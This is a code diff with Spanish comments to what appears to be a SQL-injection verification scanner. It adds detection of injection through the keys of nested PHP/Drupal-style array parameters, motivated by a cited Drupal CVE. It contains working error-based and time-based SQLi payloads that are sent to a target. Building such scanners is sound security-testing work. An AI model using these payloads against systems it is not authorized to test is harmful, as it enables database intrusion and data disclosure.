@@ -5749,6 +5749,46 @@ def _sqli_sleep_clause(op: str, sleep_expr: str) -> str:
     return sleep_expr
 
 
+_SQLI_ARRAY_KEY_RE = re.compile(r'^(.*)\[([^\[\]]*)\]$')
+
+
+def _sqli_array_key_prefix(param_name: Optional[str]) -> Optional[str]:
+    """Si `param_name` tiene sintaxis de array/dict ANIDADO estilo PHP/Drupal con al menos DOS
+    niveles de corchetes (p.ej. 'filter[name][condition][value][0]'), devuelve el PREFIJO sin el
+    ultimo nivel ('filter[name][condition][value]') -- es decir, el punto donde un payload puede
+    sustituir la propia CLAVE del ultimo nivel en vez de su valor. Devuelve None si `param_name`
+    no tiene al menos un corchete anidado (un solo nivel, p.ej. 'ids[0]', no activa esto: ahi el
+    indice casi siempre es un indice de lista elegido por quien construye la peticion, no la
+    clave de un dict interno que el backend recorra con foreach).
+
+    Motivacion (CVE-2026-9082, Drupal core SA-CORE-2026-004, CISA KEV): el codigo vulnerable real
+    (`core/modules/pgsql/src/EntityQuery/Condition.php`) hace
+        foreach ($condition['value'] as $key => $value) {
+            $where_id = $where_prefix . $key;      // $key SIN escapar -> se concatena a SQL
+            ...
+            $condition['where_args'][':' . $where_id] = $value;  // $value SI va parametrizado
+        }
+    -- la CLAVE del array anidado ('filter[name][condition][value][<key>]') es la posicion
+    inyectable; el VALOR es seguro e irrelevante para esta clase de bug. El parche real
+    (`array_values($condition['value'])`) normaliza las claves a enteros secuenciales
+    precisamente para cerrar esto.
+
+    General, no especifico de Drupal/esta CVE: cualquier framework que itere las claves de un
+    array/dict de entrada HTTP (JSON:API `filter[...]`, parametros estilo `campo[operador]` de
+    muchos ORMs/query builders, etc.) sin normalizarlas antes de usarlas en SQL/identificadores
+    tiene la misma forma de bug -- por eso esta funcion solo mira la FORMA del nombre del
+    parametro, nunca el nombre de esta CVE ni de Drupal."""
+    if not param_name:
+        return None
+    _m = _SQLI_ARRAY_KEY_RE.match(param_name)
+    if not _m:
+        return None
+    _prefix = _m.group(1)
+    if '[' not in _prefix or not _prefix.endswith(']'):
+        return None
+    return _prefix
+
+
 def _screenshot_browser_navigate(url: str) -> Optional[str]:
     """Abre la URL en un navegador Chromium headless real y toma una captura visual de la pagina
     tal como la renderiza el navegador (captura tipo 'web', distinta de _screenshot_response que
@@ -6478,6 +6518,132 @@ def verify_generic_sqli_blind(
         # llegar siquiera al fallback WAF-bypass (que si lo respetaba), dejando la investigacion
         # sin informe. Mismo deadline (_fn_t0 + budget_s) para los 4 bucles time-based de abajo.
         _tb_deadline = _fn_t0 + budget_s
+
+        # ARRAY-KEY SQLi INJECTION: para parametros con sintaxis de array/dict ANIDADO estilo
+        # PHP/Drupal (minimo 2 niveles de corchetes, p.ej. 'filter[name][condition][value][0]'),
+        # prueba el payload de SQLi como la propia CLAVE del ultimo nivel del array, dejando el
+        # VALOR intacto -- las tecnicas de arriba (error-based/boolean-blind) y las de mas abajo
+        # (time-based/WAF-bypass/backtick-identifier) SOLO prueban el payload como valor de un
+        # parametro con nombre fijo y jamas llegan a esta clase de bug, sea cual sea el dialecto
+        # SQL o el contexto de comillas probado (ver _sqli_array_key_prefix para la motivacion
+        # completa via CVE-2026-9082/Drupal SA-CORE-2026-004 -- generalizado para CUALQUIER CVE
+        # con esta forma de parametro, no solo Drupal).
+        _ak_prefix = _sqli_array_key_prefix(sqli_param)
+        if not found and _ak_prefix:
+            step(f"ARRAY-KEY SQLi: '{sqli_param}' tiene forma de array anidado -- probando el "
+                 f"payload como CLAVE ('{_ak_prefix}[<payload>]', valor intacto), no solo como "
+                 f"valor de '{sqli_param}'...")
+
+            def _ak_send(key_payload: str) -> Optional[float]:
+                _ak_params = {k: v for k, v in base_params.items() if k != sqli_param}
+                _ak_params[f"{_ak_prefix}[{key_payload}]"] = orig_value
+                t0 = time.time()
+                try:
+                    _ak_hdrs = dict(custom_headers or {})
+                    if _use_json_body and m != "GET":
+                        _ak_hdrs.setdefault("Content-Type", "application/json")
+                        _http_request(m, base_url + endpoint_path,
+                                      timeout=_SQLI_SLEEP_SECONDS + 15,
+                                      json=_ak_params, headers=_ak_hdrs or None)
+                    else:
+                        _http_request(m, base_url + endpoint_path,
+                                      timeout=_SQLI_SLEEP_SECONDS + 15,
+                                      data=_ak_params if m != "GET" else None,
+                                      params=_ak_params if m == "GET" else None,
+                                      headers=_ak_hdrs or None)
+                except Exception:
+                    return None
+                return time.time() - t0
+
+            # Error-based (barato, 1 peticion/dialecto): misma logica de senales que la ruta
+            # rapida de valor (_eb_sigs/_eb_baseline_body ya calculados arriba), reaplicada a la
+            # CLAVE en vez de al valor.
+            _ak_eb_payloads = {
+                "mysql_xp": "0 AND extractvalue(1,concat(0x7e,version()))-- -",
+                "pg_cast": "0 AND CAST(version() AS INTEGER)-- -",
+            }
+            for _ak_ek, _ak_ep in _ak_eb_payloads.items():
+                if found:
+                    break
+                try:
+                    _ak_eb_params = {k: v for k, v in base_params.items() if k != sqli_param}
+                    _ak_eb_params[f"{_ak_prefix}[{_ak_ep}]"] = orig_value
+                    _ak_eb_hdrs = dict(custom_headers or {})
+                    if _use_json_body and m != "GET":
+                        _ak_eb_hdrs.setdefault("Content-Type", "application/json")
+                        _ak_eb_r = _http_request(m, base_url + endpoint_path, timeout=15,
+                                                 json=_ak_eb_params, headers=_ak_eb_hdrs or None)
+                    else:
+                        _ak_eb_r = _http_request(m, base_url + endpoint_path, timeout=15,
+                                                 data=_ak_eb_params if m != "GET" else None,
+                                                 params=_ak_eb_params if m == "GET" else None,
+                                                 headers=_ak_eb_hdrs or None)
+                    _ak_eb_body = getattr(_ak_eb_r, "text", "") or ""
+                    _ak_new_sigs = [s for s in _eb_sigs
+                                    if s in _ak_eb_body and s not in _eb_baseline_body]
+                    if _ak_new_sigs:
+                        found = True
+                        res.verified = True
+                        res.ok = True
+                        res.confidence = "confirmed"
+                        res.evidence.update({
+                            "tecnica": "array-key-error-based",
+                            "variante_eb": _ak_ek,
+                            "payload_ganador": f"{_ak_prefix}[{_ak_ep}]",
+                            "respuesta_cuerpo_recorte": _ak_eb_body[:500],
+                            "estrategia": "array-key-error-based",
+                        })
+                        res.detail = (f"SQLI ERROR-BASED confirmada en la CLAVE de un array "
+                                      f"anidado: '{_ak_prefix}[{_ak_ep}]' (valor intacto) "
+                                      f"devolvio error de motor SQL -- la inyeccion real va en "
+                                      f"la clave del array, no en su valor")
+                        step(f"VERIFICADO (array-key error-based, {_ak_ek})!")
+                        break
+                except Exception:
+                    pass
+
+            # Time-based: reusa la MISMA matriz ctx x sleep_expr x op x comment que el bucle
+            # principal de abajo, pero el payload sustituye la CLAVE del array anidado -- el
+            # valor viaja intacto como `orig_value`, igual que en la inyeccion real.
+            if not found:
+                for ctx in _SQLI_CONTEXTS:
+                    if found or time.time() >= _tb_deadline:
+                        break
+                    for sleep_expr in _SQLI_SLEEP_EXPRS:
+                        if found or time.time() >= _tb_deadline:
+                            break
+                        for op in _SQLI_BOOLEAN_OPS:
+                            if found or time.time() >= _tb_deadline:
+                                break
+                            clause = _sqli_sleep_clause(op, sleep_expr)
+                            for cm in _SQLI_COMMENTS:
+                                if time.time() >= _tb_deadline:
+                                    break
+                                _ak_key_payload = f"0{ctx} {op} {clause}{cm}"
+                                _ak_param_name = f"{_ak_prefix}[{_ak_key_payload}]"
+                                step(f"ARRAY-KEY SQLi: probando {m} {endpoint} con clave "
+                                     f"{_ak_param_name!r} (valor intacto, time-based)...")
+                                t1 = _ak_send(_ak_key_payload)
+                                t2 = _ak_send(_ak_key_payload)
+                                entry = {"payload": _ak_param_name,
+                                         "tiempo_1_s": round(t1, 2) if t1 else None,
+                                         "tiempo_2_s": round(t2, 2) if t2 else None,
+                                         "estrategia": "array-key-time-based"}
+                                tried.append(entry)
+                                if (t1 is not None and t2 is not None
+                                        and t1 >= threshold and t2 >= threshold):
+                                    found = True
+                                    res.evidence["payload_ganador"] = _ak_param_name
+                                    res.evidence["tiempo_1_ganador_s"] = round(t1, 2)
+                                    res.evidence["tiempo_2_ganador_s"] = round(t2, 2)
+                                    res.evidence["estrategia"] = "array-key-time-based"
+                                    step(f"VERIFICADO (array-key time-based): clave "
+                                         f"{_ak_param_name!r} (valor intacto) retraso la "
+                                         f"respuesta ~{round((t1+t2)/2, 1)}s CONSISTENTE -- SQLi "
+                                         f"confirmada en la CLAVE del array anidado, no en su "
+                                         f"valor.")
+                                    break
+
         for ctx in _SQLI_CONTEXTS:
             if found or time.time() >= _tb_deadline:
                 break
@@ -6857,6 +7023,17 @@ def verify_generic_sqli_blind(
                               f"({res.evidence['inyeccion_len']} bytes) mientras que la baseline "
                               f"sin inyeccion ({res.evidence['baseline_len']} bytes) no lo contenia "
                               f"-- la entrada llega sin sanitizar al motor SQL")
+            elif estrategia == "array-key-error-based":
+                res.detail = (f"SQLI ERROR-BASED confirmada en la CLAVE de un array/dict anidado: "
+                              f"'{res.evidence['payload_ganador']}' (valor del parametro intacto) "
+                              f"devolvio error de motor SQL -- la inyeccion real va en la CLAVE "
+                              f"del array ('{sqli_param}'), no en su valor")
+            elif estrategia == "array-key-time-based":
+                res.detail = (f"SQLI CIEGA POR TIEMPO confirmada en la CLAVE de un array/dict "
+                              f"anidado: '{res.evidence['payload_ganador']}' (valor del parametro "
+                              f"intacto) retraso la respuesta de forma consistente en 2 "
+                              f"peticiones independientes -- la inyeccion real va en la CLAVE del "
+                              f"array ('{sqli_param}'), no en su valor")
             else:
                 res.detail = (f"SQLI CIEGA POR TIEMPO confirmada: {sqli_param}="
                               f"{res.evidence['payload_ganador']!r} retraso la respuesta de forma "
